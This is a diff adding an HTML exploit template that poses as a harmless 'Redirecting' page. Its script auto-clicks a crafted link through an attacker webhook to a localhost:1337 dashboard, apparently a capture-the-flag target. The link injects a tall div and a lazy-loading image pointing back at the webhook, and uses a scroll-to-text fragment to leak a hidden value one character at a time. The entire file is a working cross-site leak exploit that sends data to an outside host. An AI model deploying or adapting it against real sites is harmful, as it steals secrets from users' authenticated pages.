@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html>
+  <head>
+    <meta charset="UTF-8" />
+    <title>Redirecting</title>
+  </head>
+  <body>
+    <h1>⏳ Please wait... Redirecting in 1000 seconds</h1>
+    <script>
+      c = "{{ available_char }}";
+      identifierchar = "{{ identifier }}";
+      const webhookwithoutport = "{{ webhookwithoutport }}".replace('http://', '');
+      const webhookport = "{{ webhookport }}";
+
+      const a = document.createElement("a");
+      a.href = `{{ webhook }}/redirect?redirectTo=http%3A%2F%2Flocalhost%3A1337%2Fdashboard%3Fcok%3D%253Cdiv%2520style%253D%2522display%253A%2520block%253B%2520height%253A%252010000px%253B%2520background%253A%2520red%2522%253Esuper%2520height%2520tag%253C%252Fdiv%253E%2520asw%2520%253C%252Fcode%253E%2520%253Cimg%2520src%253D%27http%253A%252F%252F${webhookwithoutport}%253A${webhookport}%252Fhit%252F${c}%27%2520loading%253D%27lazy%27%253E%23%3A~%3Atext%3D${identifierchar}%250A${c}%26text%3Dasw`;
+      document.body.appendChild(a);
+
+      // Trigger decoy after the real tab is unloading
+      // window.open("https://example.com", "_blank", "noopener");
+
+      setTimeout(() => {
+        if (a) a.click();
+      }, 200); // 0.2 seconds
+    </script>
+  </body>
+</html>
